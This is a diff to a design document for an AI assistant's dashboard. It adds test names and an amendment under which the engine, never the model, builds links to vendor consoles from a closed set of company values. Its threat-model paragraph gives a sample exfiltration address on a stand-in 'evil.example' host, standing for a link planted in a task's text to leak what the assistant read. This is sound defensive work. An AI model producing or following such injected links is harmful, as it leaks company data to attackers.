@@ -17,6 +17,18 @@
   - `Thread.test.tsx`
   - `inert.test.tsx`
   - `components/InlineToken.test.tsx` (`checked links`), `lib/markdown.test.tsx` (`prose`), `routes/chatlet/Room.test.tsx` (`a message's links`) and `routes/live/Executors.test.tsx` (`a parked run's question opens only what the dashboard built`)
+  - for the amendment below, `internal/outside.TestEveryPlaceIsAClosedAddressOnTheVendorsHosts`
+  - `internal/outside.TestAPlacesValuesAreOnlyTheCompanys`
+  - `internal/outside.TestAnAddressOffTheVendorsHostsIsRefused`
+  - `internal/outside.TestAnAtlasValueIsReadUnderTheCompanysAccount`
+  - `internal/api/setupapi.TestAnIntegrationsVendorPagesAreTheCompanysOwn`
+  - `internal/assistant.TestAPlaceIsBuiltOnlyFromTheValuesThePersonMayRead`
+  - `internal/assistant.TestAVendorsHomeIsOfferedAndTheModelNeverReadsItsAddress`
+  - `internal/assistant.TestAPlaceOutsideTheClosedSetIsRefused`
+  - the dashboard's `outsideCard.test.tsx`
+  - `internal/assistant.TestAPlaceWithADefaultReadsTheCompanysValue`
+  - `internal/outside.TestADatadogPlaceOpensOnlyAtTheCompanysSite`
+  - `internal/assistant.TestAnExpoProjectsBuildsAreTheAtlasEntrysOwn`
 - **Cost-when-tried:** the drawer drew a folded card for every read a turn made. An answer on the Inbox that read two tasks, a table and an agent, and then both tasks again, stood six cards of about 140px each between the reader and the answer in a 560px drawer, each saying its key twice (in its summary and as its link's label), and the same record twice. An answer on Company › Brand added a blue notice per read and table cards whose CSV, XLSX and link wrapped onto a second line or not depending on the length of the title.
 - **Tag-status:** unreleased
 
@@ -233,3 +245,47 @@ as they always have. The bound is applied by the assistant's read layer
 
 The oversize card and the model's `cut` answer stay as the net for what a
 read the model narrows by hand still makes too large.
+
+## Amendment: an outside place is the engine's, never the model's
+
+Ask Crewlet could not hand a person a vendor's console: asked for "the
+Google Play link", it sent them to Crewlet's own setup screen to find the
+address themselves. **A page at an integration's vendor is offered as a
+card the engine builds, and the rule above holds unchanged**: the model
+still writes no address, and nothing it wrote is opened.
+
+- **A closed set.** Each integration's places are declared once
+  (`internal/outside`): the vendor's home, then the places people work in
+  (Play Console's app list, the Google Cloud console's API library, an Expo
+  project's builds, Datadog's monitors), each with its words in the
+  vendor's own terms and its address. The integrations' setup steps link
+  the same constants. The model names an integration and a place from this
+  set (`open_outside`), never an address.
+- **Only the company's values.** A place that takes a value (a developer
+  account, a project, a zone, a site) is built from the company's settings,
+  read as the person through `GET /setup/integrations/{kind}/places`, an
+  administrator's read that answers values and never an address; an Expo
+  project's builds only for a project whose build pipeline the person's
+  atlas search answers under the configured account, spelled as that entry
+  spells it. The model may say which of those values it means, and that
+  word is only matched against them, never written into an address. A
+  vendor's default (Datadog's site) builds its home alone. Every value is
+  held to its vendor's grammar and escaped where it stands.
+- **The vendor's own hosts.** The address is https, with no user name or
+  fragment, on a host the vendor declares, checked as it is built and again
+  before the card is drawn. A place whose value the person may not read, or
+  the company does not hold, opens the vendor's home, and the model is told
+  so.
+- **The model reads the words and the host.** It is told the place's label
+  and host, never the address, as an outside step of a read is. The card
+  shows the vendor's mark, the label, the host and one **Open in new tab**
+  (`noopener noreferrer`), never in place: the page is the vendor's, not
+  this dashboard's.
+
+**Why not let the model's address through when its host is a vendor's.** The
+threat is the one above: an address in a task's text,
+`https://play.google.com.evil.example/?d=<what it read>` or a real vendor
+host with the company's words in its query. A host list alone does not
+stop the second; a closed set of addresses filled only from the company's
+own values does.
+
